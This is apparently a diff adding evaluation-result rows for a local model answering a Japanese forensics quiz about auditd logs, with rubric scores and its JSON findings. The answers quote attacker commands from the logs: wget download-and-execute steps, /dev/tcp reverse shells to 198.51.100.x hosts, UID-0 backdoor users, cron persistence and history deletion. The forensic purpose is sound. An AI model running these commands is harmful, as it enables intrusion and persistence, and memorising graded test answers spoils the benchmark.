+(5) SOCKADDR はログに含まれていないため、外部 IP アドレスとポート番号は不明です。
+
+(6) 再侵入のために仕掛けられたものはログから確認できません。
+
+```json
+{
+  ""compromised"": false,
+  ""attacker_ip"": null,
+  ""account"": null,
+  ""login_time"": null,
+  ""c2_ip"": null,
+  ""c2_port"": null,
+  ""actions"": [],
+  ""persistence"": []
+}
+```",1,1,http://172.18.1.57:8081/,27.01,stop,2327,quiz,False,0.0,server,"{""reasoning_effort"": ""low""}",3,3,True
+2026-12-04T15:37:19,quiz-inkling2-mini-2,/home/isl/models/Inkling-2-Mini-UD-Q4_K_M.gguf,quiz_set/clean2/audit.log,1,7323,5835.6,1254.89,3239,63607.3,50.91,69.44,"{""侵害なしと判定"": true, ""攻撃元を挙げていない"": true, ""仕掛けを挙げていない"": true}","根拠は auditd ログのみです。ログには SOCKADDR、外部通信、永続化の痕跡はありません。
+
+(1) 侵害と断定はできません。ログ上は、無効ユーザーの sshd ログイン失敗（192.0.2.178 が3件、192.0.2.140 が1件、192.0.2.212 が2件）と、内部アドレスからの pubkey 成功ログイン（tanaka、deploy）が記録されていますが、悪意ある外部通信や永続化は確認できません。根拠レコード種類: USER_LOGIN, USER_AUTH, LOGIN, USER_START, USER_END, USER_LOGOUT, SYSCALL, EXECVE, CWD, PATH, USER_ACCT, USER_CMD, SERVICE_START/STOP。
+
+(2) 攻撃元 IP と侵入に使われたアカウントは不明です。失敗した無効ユーザー試行は 192.0.2.178 / 192.0.2.140 / 192.0.2.212 ですが、成功した侵入はログだけでは特定できません。成功ログインは tanaka（10.20.2.133、10.20.9.58、10.20.1.239）と deploy（10.20.6.96）です。
+
+(3) 侵入成功時刻は不明です。成功した pubkey ログインは tanaka が 2026-11-12 00:11:07 JST 頃、10.20.9.58 から 2026-11-12 00:33:50 JST 頃、10.20.1.239 から 2026-11-12 00:45:56 JST 頃、deploy が 2026-11-12 01:01:49 JST 頃です。
+
+(4) ログに記録された操作（時系列）:
+- tanaka（10.20.2.133）: `tail -n 50 /var/log/nginx/access.log`
+- tanaka（10.20.9.58）: `python3 manage.py check` → `git status`
+- tanaka（10.20.1.239）: `vim app/views.py` → `python3 manage.py check`
+- deploy（10.20.6.96）: `git pull --ff-only` → `sudo systemctl reload nginx`
+
+(5) 外部 IP とポート番号は不明です。SOCKADDR レコードはログにありません。
+
+(6) 再侵入のために仕掛けられたものは不明/なしです。ログに cron 追加、systemd ユニット追加、SSH 公開鍵追加などの永続化レコードはありません。
+
+```json
+{
+  ""compromised"": false,
+  ""attacker_ip"": null,
+  ""account"": null,
+  ""login_time"": null,
+  ""c2_ip"": null,
+  ""c2_port"": null,
+  ""actions"": [
+    ""tanaka: tail -n 50 /var/log/nginx/access.log"",
+    ""tanaka: python3 manage.py check"",
+    ""tanaka: git status"",
+    ""tanaka: vim app/views.py"",
+    ""tanaka: python3 manage.py check"",
+    ""deploy: git pull --ff-only"",
+    ""deploy: sudo systemctl reload nginx""
+  ],
+  ""persistence"": []
+}
+```",1,1,http://172.18.1.57:8081/,69.69,stop,6985,quiz,False,0.0,server,"{""reasoning_effort"": ""low""}",3,3,True
+2026-12-04T15:38:28,quiz-inkling2-mini-2,/home/isl/models/Inkling-2-Mini-UD-Q4_K_M.gguf,quiz_set/inc1/audit.log,1,7381,5892.5,1252.62,3222,63262.0,50.92,69.15,"{""侵害ありと判定"": true, ""攻撃元 IP"": true, ""アカウント"": true, ""侵入時刻（±60秒）"": true, ""接続先 IP"": true, ""接続先ポート"": true, ""スクリプトの取得・実行"": true, ""UID 0 の利用者の追加"": true, ""cron の仕掛け"": true, ""SSH 鍵の仕掛け"": true, ""痕跡の消去"": true}","(1) 侵害されています。根拠となるレコード種類: USER_AUTH（root への失敗、report への成功）、LOGIN、USER_LOGIN、USER_START/USER_END、SYSCALL/EXECVE/CWD/PATH（id, uname, cat, wget, chmod, bash, useradd, rm など）、USER_CMD、USER_ACCT、ADD_USER、SOCKADDR、PROCTITLE、USER_LOGOUT。
+
+(2) 攻撃元 IP: 203.0.113.247。侵入に使われたアカウント: report（uid=1003）。
+
+(3) 侵入成功時刻: 2026-11-12 00:13:06（JST）。
+
+(4) 時系列の操作:
+- 侵入成功後、/home/report で `id` を実行
+- `uname -a` を実行
+- `cat /etc/passwd` を実行
+- sudo 経由で `wget -q http://198.51.100.40/upd.sh -O /tmp/.upd.sh` を実行（ダウンロード）
+- sudo 経由で `chmod +x /tmp/.upd.sh` を実行
+- sudo 経由で `bash /tmp/.upd.sh` を実行
+- スクリプト内で `useradd -o -u 0 -g 0 -M -d /root -s /bin/bash svcmon` を実行（uid/gid 0 の svcmon 作成）
+- `/etc/cron.d/svcmon` を作成
+- `/root/.ssh/authorized_keys` にアクセス（key=""rootkey""）
+- `bash -c bash -i >& /dev/tcp/198.51.100.40/9001 0>&1` を試行（network_connect、失敗 exit=-115）
+- `rm /home/report/.bash_history` を実行（痕跡消去）
+- セッション終了（USER_LOGOUT）
+
+(5) 外部 IP: 198.51.100.40、ポート: 9001（SOCKADDR saddr=02002329C63364280000000000000000 → AF_INET, port 0x2329=9001, addr 198.51.100.40）。
+
+(6) 再侵入のために仕掛けられたもの:
+- uid=0/gid=0、ホーム /root、シェル /bin/bash の root 権限ユーザー `svcmon`（ADD_USER 成功）
+- `/etc/cron.d/svcmon`（CREATE）
+- `/root/.ssh/authorized_keys` へのアクセス（rootkey）
+
+```json
+{
+  ""compromised"": true,
+  ""attacker_ip"": ""203.0.113.247"",
+  ""account"": ""report"",
+  ""login_time"": ""2026-11-12 00:13:06"",
+  ""c2_ip"": ""198.51.100.40"",
+  ""c2_port"": 9001,
+  ""actions"": [
+    ""id を実行（/home/report）"",
+    ""uname -a を実行"",
+    ""cat /etc/passwd を実行"",
+    ""sudo wget -q http://198.51.100.40/upd.sh -O /tmp/.upd.sh を実行"",
+    ""sudo chmod +x /tmp/.upd.sh を実行"",
+    ""sudo bash /tmp/.upd.sh を実行"",
+    ""useradd -o -u 0 -g 0 -M -d /root -s /bin/bash svcmon を実行"",
+    ""/etc/cron.d/svcmon を作成"",
+    ""/root/.ssh/authorized_keys にアクセス"",
+    ""bash -c bash -i >& /dev/tcp/198.51.100.40/9001 0>&1 を試行（失敗）"",
+    ""rm /home/report/.bash_history を実行""
+  ],
+  ""persistence"": [
+    ""svcmon（uid=0, gid=0, home=/root, shell=/bin/bash）"",
+    ""/etc/cron.d/svcmon"",
+    ""/root/.ssh/authorized_keys""
+  ]
+}
+```",1,1,http://172.18.1.57:8081/,69.47,stop,4530,quiz,False,0.0,server,"{""reasoning_effort"": ""low""}",11,11,True
+2026-12-04T15:41:17,quiz-inkling2-mini-2,/home/isl/models/Inkling-2-Mini-UD-Q4_K_M.gguf,quiz_set/inc2/audit.log,1,7223,5691.1,1269.18,8192,162835.3,50.3,168.53,"{""侵害ありと判定"": false, ""攻撃元 IP"": false, ""アカウント"": false, ""侵入時刻（±60秒）"": false, ""接続先 IP"": false, ""接続先ポート"": false, ""スクリプトの取得・実行"": false, ""UID 0 の利用者の追加"": false, ""cron の仕掛け"": false, ""SSH 鍵の仕掛け"": false, ""痕跡の消去"": false}",,1,1,http://172.18.1.57:8081/,168.85,length,18761,quiz,False,0.0,server,"{""reasoning_effort"": ""low""}",0,11,False
+2026-12-04T15:44:06,quiz-inkling2-mini-2,/home/isl/models/Inkling-2-Mini-UD-Q4_K_M.gguf,quiz_set/inc3/audit.log,1,7488,5909.9,1267.03,8192,163136.0,50.21,169.05,"{""侵害ありと判定"": false, ""攻撃元 IP"": false, ""アカウント"": false, ""侵入時刻（±60秒）"": false, ""接続先 IP"": false, ""接続先ポート"": false, ""スクリプトの取得・実行"": false, ""UID 0 の利用者の追加"": false, ""cron の仕掛け"": false, ""SSH 鍵の仕掛け"": false, ""痕跡の消去"": false}",,1,1,http://172.18.1.57:8081/,169.45,length,23089,quiz,False,0.0,server,"{""reasoning_effort"": ""low""}",0,11,False
+2026-12-04T15:45:57,quiz-inkling2-mini-2,/home/isl/models/Inkling-2-Mini-UD-Q4_K_M.gguf,quiz_set/inc4/audit.log,1,7463,5938.5,1256.71,5291,104530.4,50.61,110.47,"{""侵害ありと判定"": true, ""攻撃元 IP"": true, ""アカウント"": true, ""侵入時刻（±60秒）"": true, ""接続先 IP"": true, ""接続先ポート"": true, ""スクリプトの取得・実行"": true, ""UID 0 の利用者の追加"": true, ""cron の仕掛け"": true, ""SSH 鍵の仕掛け"": true, ""痕跡の消去"": true}","(1) 侵害されています。根拠となるレコード種類: USER_LOGIN（失敗）、USER_AUTH（root 失敗→nagios 成功）、LOGIN、USER_START/USER_LOGIN（成功）、SYSCALL/EXECVE（id, uname, cat /etc/passwd, wget, chmod, bash, useradd, rm）、USER_ACCT/USER_CMD（sudo 実行）、ADD_USER、PATH（/etc/passwd, /etc/shadow, /etc/cron.d/dbmaint, /root/.ssh/authorized_keys）、SOCKADDR/PROCTITLE（外部接続）、USER_END/USER_LOGOUT。
+
+(2) 攻撃元 IP: 203.0.113.173（192.0.2.124 は invalid user の失敗のみ）。侵入に使われたアカウント: nagios（uid=1003）。
+
+(3) 侵入成功時刻: 2026-11-12 00:07:13 JST（audit 1794409633.495）。
+
+(4) 時系列（JST 概算）:
+- 203.0.113.173 から root への PAM 認証が複数回失敗（USER_AUTH res=failed）
+- nagios アカウントで認証成功し SSH ログイン（ses=11）
+- `id` 実行
+- `uname -a` 実行
+- `cat /etc/passwd` 実行
+- sudo で `wget -q http://198.51.100.39/fix.sh -O /tmp/.fix.sh` を実行（ダウンロード）
+- sudo で `chmod +x /tmp/.fix.sh` 実行
+- sudo で `bash /tmp/.fix.sh` 実行
+- `useradd -o -u 0 -g 0 -M -d /root -s /bin/bash dbmaint` 実行（/etc/passwd, /etc/shadow 更新）
+- /etc/cron.d/dbmaint を作成
+- /root/.ssh/authorized_keys にアクセス
+- `bash -c 'exec 2>&1 >/dev/tcp/198.51.100.39/5555 0>&1'` で外部接続を試行（失敗）
+- `rm /home/nagios/.bash_history` で痕跡消去
+- セッション終了（logout）
+
+(5) 外部接続先: IP 198.51.100.39、ポート 5555（SOCKADDR saddr 内の C6336427 = 198.51.100.39、PROCTITLE に `/dev/tcp/198.51.100.39/5555`）。
+
+(6) 再侵入のために仕掛けられたもの:
+- ユーザー dbmaint（uid=0, gid=0, home=/root, shell=/bin/bash）
+- /etc/cron.d/dbmaint
+- /root/.ssh/authorized_keys
+
+```json
+{
+  ""compromised"": true,
+  ""attacker_ip"": ""203.0.113.173"",
+  ""account"": ""nagios"",
+  ""login_time"": ""2026-11-12 00:07:13"",
+  ""c2_ip"": ""198.51.100.39"",
+  ""c2_port"": 5555,
+  ""actions"": [
+    ""203.0.113.173 から root への PAM 認証失敗（複数回）"",
+    ""nagios アカウントで認証成功し SSH ログイン（ses=11）"",
+    ""id 実行"",
+    ""uname -a 実行"",
+    ""cat /etc/passwd 実行"",
+    ""sudo wget -q http://198.51.100.39/fix.sh -O /tmp/.fix.sh 実行"",
+    ""sudo chmod +x /tmp/.fix.sh 実行"",
+    ""sudo bash /tmp/.fix.sh 実行"",
+    ""useradd -o -u 0 -g 0 -M -d /root -s /bin/bash dbmaint 実行（/etc/passwd, /etc/shadow 更新）"",
+    ""/etc/cron.d/dbmaint 作成"",
+    ""/root/.ssh/authorized_keys アクセス"",
+    ""bash -c 'exec 2>&1 >/dev/tcp/198.51.100.39/5555 0>&1' で外部接続を試行（失敗）"",
+    ""rm /home/nagios/.bash_history 実行"",
+    ""セッション終了（logout）""
+  ],
+  ""persistence"": [
+    ""ユーザー dbmaint（uid=0, gid=0, home=/root, shell=/bin/bash）"",
+    ""/etc/cron.d/dbmaint"",
+    ""/root/.ssh/authorized_keys""
+  ]
+}
+```",1,1,http://172.18.1.57:8081/,110.88,stop,8936,quiz,False,0.0,server,"{""reasoning_effort"": ""low""}",11,11,True
+2026-12-04T15:47:48,quiz-inkling2-mini-2,/home/isl/models/Inkling-2-Mini-UD-Q4_K_M.gguf,quiz_set/inc5/audit.log,1,6918,5506.0,1256.46,5315,104753.4,50.73,110.26,"{""侵害ありと判定"": true, ""攻撃元 IP"": true, ""アカウント"": true, ""侵入時刻（±60秒）"": true, ""接続先 IP"": true, ""接続先ポート"": true, ""スクリプトの取得・実行"": true, ""UID 0 の利用者の追加"": true, ""cron の仕掛け"": true, ""SSH 鍵の仕掛け"": true, ""痕跡の消去"": true}","(1) 侵害されています。根拠となるレコード種類: USER_AUTH（root への認証失敗 → report への認証成功）、LOGIN、USER_START、USER_LOGIN、SYSCALL/EXECVE/CWD/PATH（id, uname, cat /etc/passwd）、USER_ACCT/USER_CMD（sudo 経由の wget/chmod/bash）、ADD_USER、SYSCALL（/etc/passwd, /etc/shadow, /etc/cron.d/logsync, /root/.ssh/authorized_keys）、SOCKADDR/PROCTITLE（外部接続）、USER_END/USER_LOGOUT。
+
+(2) 攻撃元 IP: 203.0.113.107（sshd の hostname/addr）。侵入に使われたアカウント: report（uid=1003）。
+
+(3) 侵入成功時刻: 2026-11-12 00:04:22（JST）（audit 1794409462.616）。
+
+(4) 侵入後の操作（時系列）:
+- 2026-11-12 00:04:29 頃: `id` 実行（cwd=/home/report）
+- 2026-11-12 00:04:36 頃: `uname -a` 実行
+- 2026-11-12 00:04:42 頃: `cat /etc/passwd` 実行
+- 2026-11-12 00:05:56 頃: `sudo /usr/bin/wget -q http://198.51.100.197/sync.sh -O /tmp/.sync.sh`（ダウンロード）
+- 2026-11-12 00:06:00 頃: `sudo /usr/bin/chmod +x /tmp/.sync.sh`
+- 2026-11-12 00:06:02 頃: `sudo /usr/bin/bash /tmp/.sync.sh`（実行）
+- その後: `useradd -o -u 0 -g 0 -M -d /root -s /bin/bash logsync`（root 相当ユーザー作成）、/etc/cron.d/logsync 作成、/root/.ssh/authorized_keys へのアクセス
+- 2026-11-12 00:06:06 頃: `bash -c 'bash -i >& /dev/tcp/198.51.100.197/5555 0>&1'`（外部接続、失敗 exit=-115）
+- 2026-11-12 00:07:47 頃: `rm /home/report/.bash_history`（痕跡消去）
+- 2026-11-12 00:08:33 頃: セッション終了（logout）
+
+(5) 外部接続先: IP 198.51.100.197、ポート 5555（SOCKADDR saddr=020015B3C63364C5… を解読: family=AF_INET, port=0x15B3=5555, addr=C6 33 64 C5=198.51.100.197）。
+
+(6) 再侵入のために仕掛けられたもの:
+- uid=0/gid=0、home=/root、shell=/bin/bash のユーザー `logsync`（ADD_USER 成功）
+- /etc/cron.d/logsync（cron ジョブ）
+- /root/.ssh/authorized_keys（SSH 公開鍵の追加/参照）
+
+```json
+{
+  ""compromised"": true,
+  ""attacker_ip"": ""203.0.113.107"",
+  ""account"": ""report"",
+  ""login_time"": ""2026-11-12 00:04:22"",
+  ""c2_ip"": ""198.51.100.197"",
+  ""c2_port"": 5555,
+  ""actions"": [
+    ""id 実行（cwd=/home/report）"",
+    ""uname -a 実行"",
+    ""cat /etc/passwd 実行"",
+    ""sudo /usr/bin/wget -q http://198.51.100.197/sync.sh -O /tmp/.sync.sh（ダウンロード）"",
+    ""sudo /usr/bin/chmod +x /tmp/.sync.sh"",
+    ""sudo /usr/bin/bash /tmp/.sync.sh（実行）"",
+    ""useradd -o -u 0 -g 0 -M -d /root -s /bin/bash logsync（root 相当ユーザー作成）"",
+    ""/etc/cron.d/logsync 作成"",
+    ""/root/.ssh/authorized_keys へのアクセス"",
+    ""bash -c 'bash -i >& /dev/tcp/198.51.100.197/5555 0>&1'（外部接続、失敗）"",
+    ""rm /home/report/.bash_history（痕跡消去）""
+  ],
+  ""persistence"": [
+    ""ユーザー logsync（uid=0, gid=0, home=/root, shell=/bin/bash）"",
+    ""/etc/cron.d/logsync"",
+    ""/root/.ssh/authorized_keys""
+  ]
+}
+```",1,1,http://172.18.1.57:8081/,110.61,stop,8921,quiz,False,0.0,server,"{""reasoning_effort"": ""low""}",11,11,True
+2026-12-04T15:52:37,quiz-inkling2-mini-4,/home/isl/models/Inkling-2-Mini-UD-Q4_K_M.gguf,quiz_set/clean1/audit.log,1,3969,3124.4,1270.32,1240,23843.9,51.96,26.97,"{""侵害なしと判定"": true, ""攻撃元を挙げていない"": true, ""仕掛けを挙げていない"": true}","(1) 侵害されているとは断定できません。ログには成功した侵入を示すレコードがありません。根拠となるレコード種類は主に `USER_LOGIN`（いずれも `res=failed`、`acct=""(invalid user)""`、`exe=""/usr/sbin/sshd""`）、および正常な `USER_START`/`USER_END`（root の cron セッション）、`SERVICE_START`/`SERVICE_STOP`（fstrim、man-db）です。成功したログインや実行・通信・痕跡消去のレコードはありません。
+
+(2) 攻撃元 IP は単一には特定できません。失敗した sshd ログイン試行は複数の送信元から発生しています：192.0.2.117、192.0.2.169、192.0.2.85、192.0.2.196、192.0.2.206、192.0.2.220。使用されたアカウントは `(invalid user)` であり、有効なアカウント名はログからは不明です。
+
+(3) 侵入に成功した時刻は不明です。成功した `USER_LOGIN`（`res=success`）はログに存在しません。
+
+(4) 侵入後の操作はログから確認できません。ダウンロード、実行、持続化、外部通信、痕跡消去を示すレコードはありません。
+
+(5) SOCKADDR はログに含まれていないため、外部 IP アドレスとポート番号は不明です。
+
+(6) 再侵入のために仕掛けられたものはログから確認できません。
+
+```json
+{
+  ""compromised"": false,
+  ""attacker_ip"": null,
+  ""account"": null,
+  ""login_time"": null,
+  ""c2_ip"": null,
+  ""c2_port"": null,
+  ""actions"": [],
+  ""persistence"": []
+}
+```",1,1,http://172.18.1.57:8081/,27.07,stop,2327,quiz,False,0.0,server,"{""reasoning_effort"": ""low""}",3,3,True
+2026-12-04T15:53:46,quiz-inkling2-mini-4,/home/isl/models/Inkling-2-Mini-UD-Q4_K_M.gguf,quiz_set/clean2/audit.log,1,7323,5798.6,1262.88,3239,63571.9,50.93,69.37,"{""侵害なしと判定"": true, ""攻撃元を挙げていない"": true, ""仕掛けを挙げていない"": true}","根拠は auditd ログのみです。ログには SOCKADDR、外部通信、永続化の痕跡はありません。
+
+(1) 侵害と断定はできません。ログ上は、無効ユーザーの sshd ログイン失敗（192.0.2.178 が3件、192.0.2.140 が1件、192.0.2.212 が2件）と、内部アドレスからの pubkey 成功ログイン（tanaka、deploy）が記録されていますが、悪意ある外部通信や永続化は確認できません。根拠レコード種類: USER_LOGIN, USER_AUTH, LOGIN, USER_START, USER_END, USER_LOGOUT, SYSCALL, EXECVE, CWD, PATH, USER_ACCT, USER_CMD, SERVICE_START/STOP。
+
+(2) 攻撃元 IP と侵入に使われたアカウントは不明です。失敗した無効ユーザー試行は 192.0.2.178 / 192.0.2.140 / 192.0.2.212 ですが、成功した侵入はログだけでは特定できません。成功ログインは tanaka（10.20.2.133、10.20.9.58、10.20.1.239）と deploy（10.20.6.96）です。
+
+(3) 侵入成功時刻は不明です。成功した pubkey ログインは tanaka が 2026-11-12 00:11:07 JST 頃、10.20.9.58 から 2026-11-12 00:33:50 JST 頃、10.20.1.239 から 2026-11-12 00:45:56 JST 頃、deploy が 2026-11-12 01:01:49 JST 頃です。
+
+(4) ログに記録された操作（時系列）:
+- tanaka（10.20.2.133）: `tail -n 50 /var/log/nginx/access.log`
+- tanaka（10.20.9.58）: `python3 manage.py check` → `git status`
+- tanaka（10.20.1.239）: `vim app/views.py` → `python3 manage.py check`
+- deploy（10.20.6.96）: `git pull --ff-only` → `sudo systemctl reload nginx`
+
+(5) 外部 IP とポート番号は不明です。SOCKADDR レコードはログにありません。
+
+(6) 再侵入のために仕掛けられたものは不明/なしです。ログに cron 追加、systemd ユニット追加、SSH 公開鍵追加などの永続化レコードはありません。
+
+```json
+{
+  ""compromised"": false,
+  ""attacker_ip"": null,
+  ""account"": null,
+  ""login_time"": null,
+  ""c2_ip"": null,
+  ""c2_port"": null,
+  ""actions"": [
+    ""tanaka: tail -n 50 /var/log/nginx/access.log"",
+    ""tanaka: python3 manage.py check"",
+    ""tanaka: git status"",
+    ""tanaka: vim app/views.py"",
+    ""tanaka: python3 manage.py check"",
+    ""deploy: git pull --ff-only"",
+    ""deploy: sudo systemctl reload nginx""
+  ],
+  ""persistence"": []
+}
+```",1,1,http://172.18.1.57:8081/,69.6,stop,6985,quiz,False,0.0,server,"{""reasoning_effort"": ""low""}",3,3,True
+2026-12-04T15:54:56,quiz-inkling2-mini-4,/home/isl/models/Inkling-2-Mini-UD-Q4_K_M.gguf,quiz_set/inc1/audit.log,1,7381,5878.2,1255.66,3222,63314.5,50.87,69.19,"{""侵害ありと判定"": true, ""攻撃元 IP"": true, ""アカウント"": true, ""侵入時刻（±60秒）"": true, ""接続先 IP"": true, ""接続先ポート"": true, ""スクリプトの取得・実行"": true, ""UID 0 の利用者の追加"": true, ""cron の仕掛け"": true, ""SSH 鍵の仕掛け"": true, ""痕跡の消去"": true}","(1) 侵害されています。根拠となるレコード種類: USER_AUTH（root への失敗、report への成功）、LOGIN、USER_LOGIN、USER_START/USER_END、SYSCALL/EXECVE/CWD/PATH（id, uname, cat, wget, chmod, bash, useradd, rm など）、USER_CMD、USER_ACCT、ADD_USER、SOCKADDR、PROCTITLE、USER_LOGOUT。
+
+(2) 攻撃元 IP: 203.0.113.247。侵入に使われたアカウント: report（uid=1003）。
+
+(3) 侵入成功時刻: 2026-11-12 00:13:06（JST）。
+
+(4) 時系列の操作:
+- 侵入成功後、/home/report で `id` を実行
+- `uname -a` を実行
+- `cat /etc/passwd` を実行
+- sudo 経由で `wget -q http://198.51.100.40/upd.sh -O /tmp/.upd.sh` を実行（ダウンロード）
+- sudo 経由で `chmod +x /tmp/.upd.sh` を実行
+- sudo 経由で `bash /tmp/.upd.sh` を実行
+- スクリプト内で `useradd -o -u 0 -g 0 -M -d /root -s /bin/bash svcmon` を実行（uid/gid 0 の svcmon 作成）
+- `/etc/cron.d/svcmon` を作成
+- `/root/.ssh/authorized_keys` にアクセス（key=""rootkey""）
+- `bash -c bash -i >& /dev/tcp/198.51.100.40/9001 0>&1` を試行（network_connect、失敗 exit=-115）
+- `rm /home/report/.bash_history` を実行（痕跡消去）
+- セッション終了（USER_LOGOUT）
+
+(5) 外部 IP: 198.51.100.40、ポート: 9001（SOCKADDR saddr=02002329C63364280000000000000000 → AF_INET, port 0x2329=9001, addr 198.51.100.40）。
+
+(6) 再侵入のために仕掛けられたもの:
+- uid=0/gid=0、ホーム /root、シェル /bin/bash の root 権限ユーザー `svcmon`（ADD_USER 成功）
+- `/etc/cron.d/svcmon`（CREATE）
+- `/root/.ssh/authorized_keys` へのアクセス（rootkey）
+
+```json
+{
+  ""compromised"": true,
+  ""attacker_ip"": ""203.0.113.247"",
+  ""account"": ""report"",
+  ""login_time"": ""2026-11-12 00:13:06"",
+  ""c2_ip"": ""198.51.100.40"",
+  ""c2_port"": 9001,
+  ""actions"": [
+    ""id を実行（/home/report）"",
+    ""uname -a を実行"",
+    ""cat /etc/passwd を実行"",
+    ""sudo wget -q http://198.51.100.40/upd.sh -O /tmp/.upd.sh を実行"",
+    ""sudo chmod +x /tmp/.upd.sh を実行"",
+    ""sudo bash /tmp/.upd.sh を実行"",
+    ""useradd -o -u 0 -g 0 -M -d /root -s /bin/bash svcmon を実行"",
+    ""/etc/cron.d/svcmon を作成"",
+    ""/root/.ssh/authorized_keys にアクセス"",
+    ""bash -c bash -i >& /dev/tcp/198.51.100.40/9001 0>&1 を試行（失敗）"",
+    ""rm /home/report/.bash_history を実行""
+  ],
+  ""persistence"": [
+    ""svcmon（uid=0, gid=0, home=/root, shell=/bin/bash）"",
+    ""/etc/cron.d/svcmon"",
+    ""/root/.ssh/authorized_keys""
+  ]
+}
+```",1,1,http://172.18.1.57:8081/,69.48,stop,4530,quiz,False,0.0,server,"{""reasoning_effort"": ""low""}",11,11,True
+2026-12-04T15:58:15,quiz-inkling2-mini-4,/home/isl/models/Inkling-2-Mini-UD-Q4_K_M.gguf,quiz_set/inc2/audit.log,1,7223,5696.8,1267.9,9687,193361.7,50.09,199.06,"{""侵害ありと判定"": true, ""攻撃元 IP"": true, ""アカウント"": true, ""侵入時刻（±60秒）"": true, ""接続先 IP"": true, ""接続先ポート"": true, ""スクリプトの取得・実行"": true, ""UID 0 の利用者の追加"": true, ""cron の仕掛け"": true, ""SSH 鍵の仕掛け"": true, ""痕跡の消去"": true}","(1) 侵害されています。根拠となるレコード種類: USER_AUTH（失敗→成功）、LOGIN、USER_START/USER_LOGIN、SYSCALL/EXECVE/CWD/PATH（id, uname, cat /etc/passwd, wget, chmod, bash, useradd, rm）、USER_ACCT/USER_CMD（sudo 経由）、ADD_USER、SYSCALL（/etc/passwd, /etc/shadow, /etc/cron.d/logsync, /root/.ssh/authorized_keys, connect）、SOCKADDR、PROCTITLE、USER_END/USER_LOGOUT。
+
+(2) 攻撃元 IP: 203.0.113.112。侵入に使われたアカウント: nagios（uid=1003）。
+
+(3) 侵入成功時刻: 2026-11-12 00:04:41 JST（USER_AUTH res=success / LOGIN の時刻）。
+
+(4) 侵入後の操作（時系列）:
+- 203.0.113.112 から root 宛ての認証失敗が複数回（USER_AUTH res=failed）、続いて nagios 宛て認証成功（USER_AUTH res=success）→ LOGIN（auid=1003, ses=4）
+- `id` 実行（/usr/bin/id）
+- `uname -a` 実行
+- `cat /etc/passwd` 実行
+- sudo 経由で `/usr/bin/wget -q http://198.51.100.34/run.sh -O /tmp/.run.sh` を実行（uid=0）
+- sudo 経由で `/usr/bin/chmod +x /tmp/.run.sh` を実行（uid=0）
+- sudo 経由で `/usr/bin/bash /tmp/.run.sh` を実行（uid=0）
+- `useradd -o -u 0 -g 0 -M -d /root -s /bin/bash logsync` を実行（uid=0）→ ADD_USER acct=""logsync""
+- /etc/passwd と /etc/shadow を identity でアクセス
+- /etc/cron.d/logsync を CREATE
+- /root/.ssh/authorized_keys をアクセス
+- 外部接続を試行（syscall=42 connect、success=no）。PROCTITLE は `bash -c 'bash -i >& /dev/tcp/198.51.100.34/6670 >&1'`
+- `rm /home/nagios/.bash_history` で痕跡を削除
+- セッション終了（USER_END / USER_LOGOUT）
+
+(5) SOCKADDR の解読: saddr=02001A0BC63364220000000000000000 → AF_INET、IP = C6 33 64 22 = 198.51.100.34、ポート = 0x1A0B = 6667。なお PROCTITLE には `/dev/tcp/198.51.100.34/6670` と表示されており、ポート表記は SOCKADDR 解読（6667）と PROCTITLE（6670）で 1 だけ異なります。
+
+(6) 再侵入のために仕掛けられたもの:
+- 利用者 logsync（uid=0, gid=0, home=/root, shell=/bin/bash）
+- /etc/cron.d/logsync（cron ジョブ）
+- /root/.ssh/authorized_keys（root の SSH 公開鍵）
+
+```json
+{
+  ""compromised"": true,
+  ""attacker_ip"": ""203.0.113.112"",
+  ""account"": ""nagios"",
+  ""login_time"": ""2026-11-12 00:04:41"",
+  ""c2_ip"": ""198.51.100.34"",
+  ""c2_port"": 6667,
+  ""actions"": [
+    ""203.0.113.112 から root 宛て認証失敗（複数回）→ nagios 宛て認証成功（LOGIN, auid=1003, ses=4）"",
+    ""id 実行（/usr/bin/id）"",
+    ""uname -a 実行"",
+    ""cat /etc/passwd 実行"",
+    ""sudo 経由で wget -q http://198.51.100.34/run.sh -O /tmp/.run.sh を実行（uid=0）"",
+    ""sudo 経由で chmod +x /tmp/.run.sh を実行（uid=0）"",
+    ""sudo 経由で bash /tmp/.run.sh を実行（uid=0）"",
+    ""useradd -o -u 0 -g 0 -M -d /root -s /bin/bash logsync を実行（uid=0）"",
+    ""/etc/passwd と /etc/shadow を identity でアクセス"",
+    ""/etc/cron.d/logsync を CREATE"",
+    ""/root/.ssh/authorized_keys をアクセス"",
+    ""外部接続を試行（connect 失敗）。PROCTITLE: bash -c 'bash -i >& /dev/tcp/198.51.100.34/6670 >&1'"",
+    ""rm /home/nagios/.bash_history で痕跡を削除"",
+    ""セッション終了（USER_END / USER_LOGOUT）""
+  ],
+  ""persistence"": [
+    ""利用者 logsync（uid=0, gid=0, home=/root, shell=/bin/bash）"",
+    ""/etc/cron.d/logsync"",
+    ""/root/.ssh/authorized_keys""
+  ]
+}
+```",1,1,http://172.18.1.57:8081/,199.35,stop,18973,quiz,False,0.0,server,"{""reasoning_effort"": ""low""}",11,11,True
+2026-12-04T16:07:07,quiz-inkling2-mini-4,/home/isl/models/Inkling-2-Mini-UD-Q4_K_M.gguf,quiz_set/inc3/audit.log,1,7488,5965.5,1255.23,25280,524955.2,48.15,530.92,"{""侵害ありと判定"": false, ""攻撃元 IP"": false, ""アカウント"": false, ""侵入時刻（±60秒）"": false, ""接続先 IP"": false, ""接続先ポート"": false, ""スクリプトの取得・実行"": false, ""UID 0 の利用者の追加"": false, ""cron の仕掛け"": false, ""SSH 鍵の仕掛け"": false, ""痕跡の消去"": false}",,1,1,http://172.18.1.57:8081/,531.32,length,74353,quiz,False,0.0,server,"{""reasoning_effort"": ""low""}",0,11,False
+2026-12-04T16:08:58,quiz-inkling2-mini-4,/home/isl/models/Inkling-2-Mini-UD-Q4_K_M.gguf,quiz_set/inc4/audit.log,1,7463,5949.8,1254.33,5291,104654.3,50.55,110.6,"{""侵害ありと判定"": true, ""攻撃元 IP"": true, ""アカウント"": true, ""侵入時刻（±60秒）"": true, ""接続先 IP"": true, ""接続先ポート"": true, ""スクリプトの取得・実行"": true, ""UID 0 の利用者の追加"": true, ""cron の仕掛け"": true, ""SSH 鍵の仕掛け"": true, ""痕跡の消去"": true}","(1) 侵害されています。根拠となるレコード種類: USER_LOGIN（失敗）、USER_AUTH（root 失敗→nagios 成功）、LOGIN、USER_START/USER_LOGIN（成功）、SYSCALL/EXECVE（id, uname, cat /etc/passwd, wget, chmod, bash, useradd, rm）、USER_ACCT/USER_CMD（sudo 実行）、ADD_USER、PATH（/etc/passwd, /etc/shadow, /etc/cron.d/dbmaint, 